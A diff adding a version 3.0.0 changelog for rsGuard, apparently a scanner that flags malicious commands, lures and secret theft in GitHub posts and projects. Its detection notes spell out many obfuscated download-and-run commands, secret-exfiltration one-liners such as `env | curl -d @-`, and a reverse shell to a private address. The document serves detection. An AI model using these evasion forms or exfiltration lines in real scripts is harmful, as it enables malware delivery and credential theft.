@@ -1,5 +1,204 @@
 # Changelog
 
+## 3.0.0
+
+New: rsGuard looks at a whole project before you open it.
+
+- `rsguard repo owner/name` reads a repository without cloning it, and `rsguard folder my-project` a folder on your computer. Both say what would start by itself when you open the folder, install, build or test it, use Git in it or let an
+  AI assistant into it, with the file and the line. Tasks of VS Code that start with the folder, with the tasks, settings and scripts behind them, hooks and programs of AI assistants, settings and hooks of Git, dev containers and install scripts are read one by one.
+- They name what looks like an attack: a command that downloads and runs something as soon as the folder is opened, a font or picture that is a program, code pushed out of view, a program that runs what a server sends it, an address written in Base64 in an
+  `.env` file, and scrambled code that starts by itself. What honest projects do as well stands in a list of its own.
+- Nothing is written, started or opened. A repository is read in four requests, and one more for each script whose name does not say that it is one, so it works without a token. Files that a repository keeps out of its own archive are asked for one by one. Whatever could not be read is named, and nothing found never means "safe".
+- A script without a telling name, such as `bash .vscode/setup` or `node start.abc`, is read when a task, a hook or another script starts it. The same goes for hooks in the folder that `core.hooksPath` names and for settings behind a link.
+- Such a script is looked for where the program would look: in the folder that a task or a server of an assistant starts in (`cwd`), in the folder of its own `package.json`, behind `cd`, `--prefix` and links, with other capital letters, and without `.cmd`,
+  `.bat` or `.js` at the end of its name.
+- It is also looked for behind two `cd` in a row, in a folder that the settings name, as a task of gulp or Grunt, and in `NODE_OPTIONS` or `BASH_ENV` of an assistant or a terminal. A command that is put together from variables next to it is read with their values.
+  The programs that `.npmrc` and `.yarnrc.yml` name count as well.
+- The settings and hooks of Git are found wherever Git takes them from: a bare repository in a folder of the project, a file `.git` that names another folder, `commondir`, a second worktree, `include.path`, and links in place of these files.
+  Hooks are looked for in every folder that Git works in, also behind `core.worktree` and in a bare repository without settings. Programs that Git LFS starts by its settings count as well.
+  A folder with thousands of files, such as `.git/objects`, is not read, and that is said when something leads there.
+- A download is followed on its way into the shell: `| FOO=1 bash`, `|& bash`, `| $SHELL`, `x=$(curl y); eval "$x"`, and a file that a later part of the command starts, such as `wget x/a.sh && sh a.sh`. The rules for posts judge such a command as well.
+  A well-known installer behind a proxy or next to a second address counts as unknown.
+- An `.envrc` or a hook in `.husky` that downloads something and runs it is named with its line.
+- `--json` escapes signs that a terminal obeys, also for `check` and `scan`.
+
+The rules for commands, for English wording and for the files of a pull request were taken apart piece by piece, and the tests had to notice each missing piece. Now every spelling in them has a line in one of the tests. The browser extension got the same treatment.
+
+Rules:
+
+- A very long part in a command switched off the rules for it: an address of more than 600 characters, as signed links often are, a long header, an option many times, a long `A=...` in front of the shell, or an HTML tag with a long
+  attribute in the middle of a word. A long address, a long title of a link or a long description of an image kept a file apart from its password. In the files of a pull request long texts and comments between two brackets did the same.
+- A remark, an empty line or a second `\` between the lines of a command hid it, such as `curl x |` with `# now run it` below and `sh` below that. Bash and PowerShell run such a command. The files of a pull request are read the same way.
+- A sentence about a login next to the link hid "password for the archive is 1234", `password → 1234` and the same words in other languages. In front of `Password: 1234` in the same line it did so too.
+- A server that somebody names `10.files.example` or `192.168.files.example` was taken for an address in the reader's own network, so commands and links that lead there got no label. `localhost.files.example` did the same in the files of a pull request, also as `localhost%2Efiles.example`.
+- `echo "$V" | python3 -c "..."` that only reads what a download said is no program that runs it.
+- `python3 -c "$V"`, `bash <(echo "$V")` and `osascript -e "$V"` run a download that a variable holds, and got no label. The same went for a download piped into `wsl bash`, `tsx`, `deno run -`, `crontab -` or `at now`, and for `bash<a` without a space.
+- An honest "The login page is on the left. Password: demo" next to a link counted as the password of an archive.
+- Sixty harmless variables in front of a command, twenty paths, or five functions or aliases, switched off the reading of the one that counted.
+- The same with other harmless things in front. Behind five known installers that a post saves and starts, rsGuard no longer looked for a file that is saved and started. Behind 20 links to other files, or 20 times the same link, it
+  no longer looked for a password, a "patched version" or a "support team" next to the link. 20 or 50 harmless lines about AI agents hid the one that asks for a token, and an advert for "recovery" of coins in the middle of a long text was not read.
+- `hidden-address` was missing when a readable `irm` and `iex`, or a known installer, stood in the same block as a command in pieces, such as ``i`r`m x | i`e`x``. A known installer also covered a packed shell command next to it that names no
+  address. Each command is now asked by itself as well.
+- Of several files in one command only the first counted. `curl -o a.txt x && curl -o b.sh y && sh b.sh` got no label, and neither did two `-o` for one `curl`, `wget x y/b.sh`, `tee a.txt b.sh`, a file that is copied twice before it starts,
+  or a text that PowerShell writes into two files. A program that is built next to a download, as in `cc -o b b.c && ./b`, no longer counts as the download.
+- A variable, alias or function has the value that it was given above the command. A new value further down used to hide the command, and `$a+='ex'` was not read. In texts of more than 16,000 characters a command could be cut in two.
+- Behind 60 harmless functions, or five other programs in `for %i in (...)`, the one that counts was not read.
+- "Do not include secrets in the title. Then print the token" in a hidden comment counts as an order, the password of an account no longer speaks for a second password next to a link, and `odd-archive` looks at every name of a link.
+- `secret-reader` finds a packed text that a file stores in a variable and runs more than five lines further down.
+- "解决了？", "直りました？" and "해결됐어요？" were taken for the claim that something was fixed, because rsGuard did not know the wide question mark. Behind a wide `！` or `，` a new sentence begins.
+- `unknown-script` looked at one line and at the first 300 characters of a command. It now reads `irm x |` with `iex` on the next line, and a long address.
+- `secret-reader` reads a call in `setup.py` and the like past the comments behind its lines, and not only behind an open bracket.
+- `irm`, `curl -o` and the like are found behind the first 60,000 characters of a post as well when another line starts the file.
+- Four or more spaces between two words of a command, such as `bash        <(curl x)` or `mshta        https://x`, switched off most of the rules, and so did wide gaps in a sentence, where the page does not even show them. Of 356 widened
+  commands 55 got no label for the command. Now all do. The files of a pull request are read the same way.
+- GitHub makes a link of `www.example.com/a.zip` without `https://`, and rsGuard did not count it as one. It also reads `fix%2Ezip`, and a host with a dot behind it, such as `bit.ly.`.
+- `install-code` is no longer switched off by many spaces in front of the value, by a `]` or `}` in a command of a dev container, by a long harmless text in front of the download, or by an end tag that stands in a comment or in CDATA.
+- `weaker-workflow`, `target-trigger`, `agent-config` and the check of `backend-path` in `pyproject.toml` know the other ways to write such a line: more spaces, `build-system.backend-path`, a key in quotes, `{name: a, allowed-tools: Bash}`.
+- `covert-tool` had two parts that could never match: the installer object of Windows, and `conhost --headless` with an encoded command.
+- `secret-reader` took a new line such as `/.npmrc` in a `.gitignore` for a link to a file with secrets. It looks for real links now, and works out where they lead. A link to the `.npmrc` of the same
+  repository is fine, and one from the main folder to the shared secrets of a codespace is found.
+- "Is this completely safe?" counts as a question, and "100% safe" as an answer.
+- "This is not a virus" counted as a warning, because "virus" is a word of other languages too.
+- A line with "sign-in" or "log-in" in front of the password counts as a login, like "login" and "username".
+- A known installer in a command no longer covers a second address next to it in spellings that `curl` and `wget` open and rsGuard did not read: `host?x`, `host#x`, `%2e` for a dot, `http:/host`, a name with
+  `_` in it and `host\/a`. To `wget` the flags `-d`, `-H` and `-m` take no value, so what follows them is an address. `curl` also takes the first letters of options such as `--resolve`.
+- `irm host_a.example/x | iex` and the other spellings above count as an address without `https://` too.
+- Commands that PowerShell puts together with `-replace 'Q'`, `-split 'Q' -join ''` or `.Trim('Q')`, and with double quotes, are read.
+- A file that one step saves and another one starts is found in many more spellings: behind `sudo -E`, `nohup`, `env A=1` or `timeout 5`, with `sh -c "sh a"`, `eval "$(cat a)"` or `bash <(cat a)`, with `cmd /q /c`, `start "" /d`,
+  `Start-Process msiexec -ArgumentList` or `[Diagnostics.Process]::Start`, under a new name after `mv`, `copy` or `Rename-Item`, and with a name of one letter. `DownloadString` in one code block and `iex` in the next are found too.
+- `curl a |\` with the shell on the next line, `s\h`, `${IFS}`, `{curl,x}` and `/usr/bin/curl` no longer hide a download. `nc`, `ssh`, `dig`, `lynx` and others that send text into a shell count, and so do `bash </dev/tcp/...`,
+  `python3 <(curl ...)` and `php -r "eval(file_get_contents(...))"`.
+- A known installer does not cover a second address behind `2>&1`, in `` `echo x` `` or on the next line, a `sed` between the download and the shell, or a file that `sed` points to another host before it is started.
+- A heading right below a paragraph such as `[a]: <!--` lost a comment that GitHub can show there.
+- An HTML comment is taken out of the text only where GitHub takes it out as well. In a footnote, behind `[a]:`, below a single `=`, after an empty task and in some more places GitHub shows the text, and rsGuard did not read it.
+  A million random texts were compared with cmark-gfm, the program that GitHub uses, and none of them hid a word that GitHub shows.
+- Commands for PowerShell are read the way PowerShell 7.4 reads them: `irm -Headers @{...} host`, `-Uri:host`, `& 'irm'`, `sal g irm`, `fix'.'example`, `[scriptblock]::'Create'`, `DownloadStringTaskAsync`, `[Net.WebRequest]`,
+  `pwsh -c (irm ...)`, and a file that `Set-Content`, `$x > a.ps1` or `WriteAllText` saves and `& (gi a.ps1)` or `Import-Module` starts. Of 1,500 random commands that download a script and run it, 323 got no label before. Of
+  86,000 others with these changes, none did.
+- Lines for `cmd.exe` are read the way it puts them together: `set a=cu` and `%a%rl`, `%a:~2%`, `%a:@=%`, `for %i in (curl) do %i`, `cu"rl"`, `cu%nothing%rl` and `%COMSPEC%`. A saved file is found behind
+  `cmd < a.bat`, `type a.bat | cmd`, `if exist a.bat a.bat`, `@a.bat`, `wscript //nologo`, `for /f %i in (a.txt) do %i` or `set /p x=<a.txt`, under a name with a space, and where `>a.bat` stands in front of the
+  command. Of 1,500 random lines that download and run something, 232 got no label before. Of 48,000 others with these changes, one did. They ran in the `cmd` of Wine, with harmless stand-ins for `curl`,
+  PowerShell and the others, and not in Windows.
+- The same for the Terminal of a Mac. `pbpaste | sh` and `eval "$(pbpaste)"`, `osascript <(curl x)`, `run script (do shell script "curl x")`, `"cu" & "rl x"`, `sh =(curl x)`, `ruby -e "$(curl x)"`, `$(printf c)url`, `a=cu;b=rl;$a$b`,
+  a command that `rev` or `tr` turns round first, one inside of `os.system("...")` or `sh -c \"...\"`, and a file that `installer -pkg` or `chmod +x fix; open fix` starts. Of 1,500 random lines,
+  489 got no label before. Of 72,000 others with these changes, 13 did, nearly all of them packed two or three times. They ran in zsh, with harmless stand-ins
+  for `curl`, `osascript`, `open` and the others, and not on a Mac.
+- The same for bash on Linux: `bash -x <(curl x)`, `bash -ec "$(curl x)"`, `busybox sh`, `source /dev/stdin < <(curl x)`, `` `echo sh` <(curl x) ``, `trap "$(curl x)" EXIT`, `read -r q < <(curl x); eval "$q"` and the same with `mapfile`
+  or `printf -v`, `curl x | xargs -0 sh -c`, `curl x | while read l; do eval "$l"; done`, `echo x | xargs curl | sh`, a download inside of a function or an alias, a command that `tr -d`, `sed` or `${q//Q/}` cleans up first, and one in
+  Base32 or in `bytes.fromhex("...")`. Of 1,500 random lines, 534 got no label before. Of 27,000 others with these changes, nine did, all of them packed two or three times. They ran in bash, with harmless stand-ins for `curl` and the others.
+- `curl x | \` at the end of a line was only read together with the next one in a code block, and there only with a few spaces in front of the shell. Now it is found in plain text, lists, quotes and `<p>` too, and so are `set a=curl` on one line with
+  `%a%` on the next, `**curl x | sh**`, `. <(curl x)` with spaces in front, and commands in a table that need a `\|`.
+- Outside of a code block a line now also belongs to the one above it after `sal g irm` or `Set-Alias`, after `Run this: a=curl`, in a command of three or more lines and in the text that `osascript <<EOF` gets. In a list where every step has
+  its own `` `code` `` the steps are read together. `` \` `` starts no code, and `>a curl x; sh a` is found in a block of four spaces.
+- `$x = irm x; Set-Content a.ps1 $x; & ./a.ps1` was only found with every command on a line of its own. `irm -Uri:"$($x)" | iex` and `Start-Process pwsh "-File a.ps1"` were missed too.
+- `deno run -A https://x`, and `cat <&3 | sh` after `exec 3<>/dev/tcp/...`.
+- A known installer got a label when a comment line in the same code block had a link in it, such as `# Get sdkman (https://sdkman.io/)`, or a setting pointed to `localhost`. The older installer of PDM is known too.
+- "Install Rust, then `git clone` this and build it" got a label for the second address. A clone from GitHub, GitLab or Codeberg next to a known installer no longer counts, unless one of the next lines starts a script.
+- "It **works** now", "f<b></b>ixed it", "it [helped](https://...) me" and a sentence with hard line breaks were not read as a claim, a request or a warning, because rsGuard looked at the text with the signs in it. It reads what the page
+  shows as well now. Of 8,500 sentences in 17 languages with a claim in them and Markdown, HTML or entities around it, 2,300 were missed before. Of 139,000 others with the change, 35 were.
+- A post that warns of malware gets no strong label, and neither does one that asks whether something is safe. The warning also counted when nobody could see it: in the title of a link, in the words for an image, in `[//]: # (...)`, in a footnote that nothing points to
+  or in a closed `<details>` that does not hold the command as well. Only what the page shows counts for this now. "This is **not** a virus" was taken for a warning too, because of the stars.
+- GitHub makes a coloured box of a quote that begins with `> [!TIP]`, `> [!NOTE]` and so on, also with a `\` or a `<br>` in that line. What stands in it are words of the author, but rsGuard took the box for a quote of somebody else and gave a lure in it only the weaker label.
+- `secret-reader` knew few ways to read secrets and to send them. It finds `env | curl -d @-`, `cat ~/.npmrc | nc host 443`, `curl "https://x/$(printenv | base64)"`, `requests.post(..., data=os.getenv("NPM_TOKEN"))`, `print(hexlify(...))` and code that is
+  packed in Base64, hex, octal numbers or ROT13 and started, in files that run by themselves. Of 1,400 random changes to a `Makefile`, a Git hook, `setup.py` or `conftest.py` that do such a thing, 830 got no label before. Of 4,300 with the change, only those are left that
+  print secrets as they are, and GitHub takes these out of its logs. Of 8,000 such files from 4,000 packages on PyPI three get the label, and all three do send a token somewhere. A `.npmrc` that sends a token to a bare IP address counts too.
+- The same in the settings files of JavaScript tools that run by themselves, such as `vite.config.js`, `eslint.config.js`, `gulpfile.js` and `.pnpmfile.cjs`: `JSON.stringify(process.env)` that goes out with `fetch`, `https.request`, `net.connect`, `axios` or a DNS
+  lookup, and `eval(atob(...))`, `new Function(...)`, `vm.runInThisContext`, `node -e` and `import('data:...')` with a packed text. Of 2,846 random files that do such a thing, 2,030 got no label before. Of 6,631 with the change, all do. None of 3,031 honest settings files from npm
+  gets one.
+- The same in `build.gradle`, `build.gradle.kts`, `build.rs` and `binding.gyp`: `System.getenv()` or `env::vars()` that goes out through `openConnection()`, `HttpClient`, `TcpStream`, `ureq`, `reqwest` or a `curl` that the file starts, `<!(...)` with such
+  a command, and `evaluate(new String("...".decodeBase64()))`. Of 2,849 random files that do such a thing, 2,016 got no label before. With the change all do. Of 5,000 honest build files from npm and crates.io none gets one.
+- `secret-reader` read a file line by line, so a command that goes on behind a `\` was missed: `curl -s \` with `-d "$(env)" \` and the address below it. It puts such lines together now, the ones behind a pipe or an open bracket too, and finds
+  `| (sh)`, `| >/dev/null sh`, `| { :; sh; }`, `e'n'v` and `$(command -v sh)` in a Git hook or a `Makefile`. bash ran 15,439 lines that send secrets or start a packed command, with harmless stand-ins for `curl`, `wget` and `nc`. 5,804 of them did it, 2.6.3 missed
+  2,922 of these and now two are missed. Of 25,800 honest scripts and settings files from PyPI and npm, most of them tried under the name of a file that runs by itself, 61 get the label, and 44 got it before.
+- `install-code` missed a build event of Visual Studio that goes on behind a `^`, and `c^url` in `initializeCommand` of a dev container.
+- `install-code` reads a command the way `cmd.exe` and MSBuild do before it judges it: `cu%no%rl`, `set q=cu` with `%q%rl`, `curl>nul`, `curl,-s`, `C:\Windows\System32\curl.exe`, and in a project file `%63url` and `$(Name)` with a property from the same change. `msiexec /i` and `regsvr32 /i:` with an
+  address count as a download. The `cmd` of Wine ran 5,705 lines like these with harmless stand-ins, and all 4,102 that did their work get the label.
+- `install-code` also looks at a property that gets a new value when the command that uses it stands in an old line or in another file of the pull request. GitHub shows three lines around a change, so rsGuard fetches the project when
+  the command can stand further away, up to ten files for each hundred that a pull request changes. A new version of the same file gets no label. It tries every value of a name that has more than one, and reads items such as `@(Name)`, CDATA and a `>` in quotes.
+  MSBuild ran 755 random changes of this kind, and 2.6.3 found none of them. In 509 the command stood in the file that changed, and all of these get the label but for the few that load the same address as before. In the other 246 it stood in a file
+  that the pull request does not touch, and 146 of them are missed. The number of honest project files with the label stays at eight.
+  A project with more names than rsGuard can try in a few seconds counts as a file that was not read.
+- `install-code` works out the functions of MSBuild: `$(Name.Replace('Q', ''))`, `$([System.String]::Concat('cu', 'rl'))`, `$([MSBuild]::ConvertFromBase64('...'))`, `@(Name->'%(Identity)rl', '')` and others. MSBuild 8.0 could work out 18,837 of 20,000 random
+  expressions, and rsGuard gave the same text for each. Functions that read a file, the registry or the environment are not followed.
+- A line that begins with `>` in a code block is no quote. `> irm ... | iex` with the sign of the console in front, and `>a.bat curl ...`, got no label or a weaker one in a post without the usual words around it. On 369,826 public posts from 48 random hours no
+  other result came out.
+- A workflow with the line ends of an old Mac hid `pull_request_target`, because the whole file is one line for GitHub's list of changes. YAML starts a new line there, and so does rsGuard now.
+- `clone-and-run` did not see a clone with `--depth 1`, `-b main` or another option that takes a value.
+- "What's app" counts as WhatsApp in ads, and "I've reported both accounts" as a warning. Only one account did before.
+- The same in a `Rakefile`, a `Gemfile` and `extconf.rb`: `ENV.to_h` or `ENV['NPM_TOKEN']` that goes out with `Net::HTTP`, `URI.open`, `TCPSocket` or a `curl` in backticks, and `eval` or `system` with a text from `Base64.decode64`, `unpack1('m')`, `[...].pack('C*')` or
+  `'...'.reverse`. Of 2,726 random files that do such a thing, 2,546 got no label before. With the change all do. Of 13,000 honest files from 16,000 gems, eight get the label and four of them got it before too. The four new ones send a password or a post to a site.
+- `data = environ` after `from os import environ` counts as reading every variable. A pattern with a `+` in it, such as `http.get(re.compile("(.+?)"))`, is no address put together, and `~/.ssh/config` holds no key.
+- `install-code` also looks at `initializeCommand` of a dev container, which VS Code runs on the computer itself before there is a container. Of the first 100 public projects that GitHub finds for it, none downloads anything there.
+- `install-code` reads Visual Studio projects, `.props` and `.targets` too. A `PreBuildEvent` or an `<Exec Command="...">` that loads something with `curl`, PowerShell, `certutil` or `bitsadmin`, runs encoded text or starts a `.vbs` file gets the label, also when letters are
+  written as `&#x63;`. Sophos found 111 repositories on GitHub with such a backdoor in 2025. No report of a pull request that adds one is known. MSBuild ran 440 random projects that download something: 2.6.3 found none of them, now all get the label. Of 3,500 honest
+  files from NuGet, PyPI and npm eight get it, and all eight do load a program during the build.
+- `hidden-code` adds up gaps with only `;`, `/**/` or `true;` between them and counts tabs and wide spaces in full. It reads Git hooks and looks for commands in shell scripts, not only for brackets. In 397,000 files from PyPI and npm nothing changed.
+- A command in Base64 is unpacked up to three times, and one in the quotes of a second shell, such as `bash -c 'echo '\''...'\'' | sh'`, is read as that shell gets it.
+- `zsh -c "$(<a.command)"`, `echo '. ~/a' >> ~/.bashrc`, `f=/tmp/a; curl -o /tmp/a x; sh $f`, `${u}l` after `u=cur`, and `>/tmp/a $u x` start a saved file as well.
+- Below a line or a heading in a quote that stands in a list or a footnote, `<b>` starts a block of HTML, so a `<!--` behind it is shown on the page. rsGuard took it for a comment.
+- `install-code` reads a `package.json` the way npm does: `"post\u0069nstall"`, a name in an old line with a new command below it, `node -pe`, `sh -ec`, `perl -e`, `php -r`, `deno eval`, `cu""rl`, backticks and `<(...)`. Of 2,900 packages on npm one more gets the
+  label, and it does run code from the command line.
+- In a workflow `on: "pull\x5frequest_target"`, `? on`, `on: *x`, a value on a line of its own or behind `>-`, `!!str` or `&a`, and `{uses: a/b@v4, name: x}` are read like any other spelling. `persist-credentials: !!str false` is no protection less.
+  400,000 random changes were compared with a YAML reader, npm and the JSON reader of VS Code.
+- VS Code drops a sign that is no escape, so `"folder\qOpen"` in `tasks.json` starts a task too. A `.devcontainer.json` in the main folder is read like one in `.devcontainer/`.
+- A table with `curl https://x` in one row and `sh test.sh` in the next got a label for it.
+- `finger`, `ssh`, `pcalua`, `conhost`, `forfiles` and `wmic` are found when quotes or variables split their names, and so are `mshta about:<script src=...>`, `ssh a@x.example | cmd`, a file that `certutil -decode` turns into another one,
+  and `$c=gcb;$c|iex`, which runs what the page has put into the clipboard.
+- `awscli.amazonaws.com` and `go.dev/dl` are known installers.
+- Three waves (`~~~`) or backticks in the middle of a line switched `archive-password` off for the whole post, and "Same error~~~" is enough for that. So did a code block that is empty, or that ends together with a quote or a list, and there
+  tags inside of a command were not looked through either. rsGuard now starts and ends a block where GitHub does. Of 28,400 random posts with such signs, in which cmark-gfm shows a link with a password as text, 9,000 got no label for it before. Now all do.
+- For the rules, the title of an issue stands in front of its text. A title that begins with `<!--` or with three backticks made all of the text a comment or a code block, and with the comment no rule saw it. A title is plain text now. The same goes
+  for pull requests, discussions and releases.
+- `irm x | iex > $null`, `irm x | iex --` and a line with only `--` below the command were taken for the shell of Elixir, which has the same name, and got no label. `curl x | python3` with `-c 1` in the next line and `curl x | xargs -0 sh -c --` were
+  missed too. 874 lines for PowerShell and 1,425 for bash, each a known command with something behind it, ran with harmless stand-ins: of those that started the download, 86 got no label before, and now all do.
+- One word in bold, in italics or in tags was enough to get past most rules that look at words: `**Password**: 1234` below a link to a file host, `I hired **a** hacker`, `call <b>this</b> number`. Only claims, requests and warnings were read as the page
+  shows them. Now all of these rules do that, and so do `iex (**irm** x)` and `**curl** -LO x`. In 5,179 texts from the tests one word at a time was written in such a way. Of the 123,570 posts
+  that this made, 37,659 lost a label before, and none does now.
+- `cmd` runs `curl x | (cmd)`, `| ^cmd`, `| ,cmd`, `| >nul cmd` and `& if 1==1 a.bat` like the plain command, and a shell does the same with `| >/dev/null sh`, `| $SUDO sh`, `| A="x y" sh`, `| { :; sh; }` and `; if true; then sh a; fi`. 10,081 lines ran in the `cmd` of Wine
+  and 2,664 in bash, each with something in front of a command, behind it or in the line next to it, and with harmless stand-ins for `curl` and the others. Of the 10,267 that started the download, about 780 got no label before.
+  Now seven get none. Four of them are a file name in brackets on a line of its own, which is mostly not meant as a command.
+- The rules that only ask for a review leave quotes alone. A post that is one quote from beginning to end quotes nobody, so they read it like any other.
+- In Turkish "bende de aynı hata oldu" (I had the same error) counted as "it worked", which could help to hide an honest report. Ukrainian words with the apostrophe of the Ukrainian keyboard (`ʼ`) are read.
+- GitHub leaves out the changes of large files. rsGuard fetches some of them and says how many it could not read, but it did neither for Visual Studio projects, `action.yml`, `pyproject.toml` and languages such as Go, C# and Rust. A file that is moved
+  to where an install or a build starts it, such as `notes.txt` to `setup.py`, is read like a new one.
+- `curl x &> a.sh; sh a.sh` counts, and a digit at the end of an address, as in `a.ps1>b.ps1`, no longer hides the name of the saved file.
+- An exploit in a report that calls back to `attacker.com` or to an address of a private network, such as `bash -i >& /dev/tcp/10.0.0.1/4444`, is no lure. Neither is one that
+  loads something from `attacker.com` or `evil.com`.
+- The name of a saved file, as in `wget -O install.sh`, is no address, so such a line with a known installer gets no label.
+- `coin-recovery` knows "I hired a hacker". `fake-notice` leaves surveys on every page of Typeform alone. "Neither this nor that fixed it" is no claim that something worked.
+- Vietnamese and other text whose accents are signs of their own, as some programs write it, is read like any other.
+- A download in a variable is followed into every file that it is written to, also with `echo "$x" | tee a.txt b.sh`, and into another variable, as in `y=$x; sh -c "$y"`. Only the first file counted, and `tee` did not. `secret-reader`
+  follows a packed text into a second name the same way.
+- `misleading-link`, `odd-archive` and `support-chat` knew a link only when its address stood right behind the name. They now read a name whose address stands further down, an address in `<` and `>`, and `<a href>` as well, and a password next to such a link counts.
+  When a post defines the same name twice, the first address counts, as on GitHub. `fake-notice` took the last one.
+- `weaker-workflow` missed an action that lost its commit in one place when the same action kept one in another place, and a second `write-all` next to one that was there before.
+
+Browser extension:
+
+- GitHub makes a link out of `https://x|sh` in plain text, and the `|sh` was lost for the extension. Steps in a list, quotes and lines behind a `<br>` had empty lines between them that kept two halves of a command apart. 17,000 posts gave the same
+  signals on a page as in the workflow, but for text that GitHub shows differently.
+- The words for an image and the ones of a closed `<details>` stood in the text like all others, so a warning in them counted too. 440 posts were compared as GitHub shows them.
+- The page to try the extension on had "looks like malware" in its own box, and that made its label weaker.
+- Three waves or backticks that a page shows as text no longer count as the start of a code block, neither in a post nor in a title.
+
+Engine and report:
+
+- When somebody posts or pushes while a sweep reads a list of more than a hundred, the last post of a page moves to the next one. The sweep read it twice, counted it twice, and said of the second one that a maintainer had made it visible again. It counts once now.
+- A post is checked in about two thirds of the time. 9,071 comments, issues and reviews from one hour of GitHub take 8 seconds, and took 13 before.
+- What maintainers write into the issue that `alert-issue` opens stays there. The next find used to write the whole text anew, and their notes were gone.
+- When a rule fails on one post, the run goes on with the others and says which post was not checked. No post that makes a rule fail is known.
+- With `maintainer-approval` the line "Protect mode would hide ..." also counted the posts that a maintainer had approved.
+- `bot-login` had to be written with the same capitals as the account. With others, rsGuard did not see that a maintainer had deleted its warning, and `alert-issue` opened a new issue in every run.
+- An empty `reply` turned the warnings off without a word, for example `${{ vars.REPLY }}` when nobody has made that variable. An empty `reply` or `bot-login` counts as not set now.
+- `state-file` never replaces a file that is not from rsGuard, and does not write through a link. The run says so instead. A sweep that is stopped while it writes leaves the old file whole.
+- `rsguard check` stops with an error after 64 MB. A pipe or a device without an end used to fill the memory of the computer.
+- The name of a file in an error message can no longer give orders to a terminal, or to GitHub in the log of a workflow.
+
+Setup check:
+
+- Lists in brackets with a quoted entry that holds a comma or a bracket, `[cron: '...']`, `{a:}` and the text below `- |` were read wrongly. 337 workflow files of other projects are now read like PyYAML reads them, but for text blocks and aliases, which the check does not need.
+- A file that runs rsGuard only for `pull_request`, `pull_request_review` or `pull_request_review_comment` was not seen at all, and the check said that nothing runs rsGuard. `Mode: protect` is read like `mode: protect`, as GitHub does.
+
 ## 2.6.3
 
 The browser extension did not start on pages of accounts whose name begins with `login`, such as `github.com/login-tools`. It gave no warning there and blocked no copying. The line that keeps it away from the
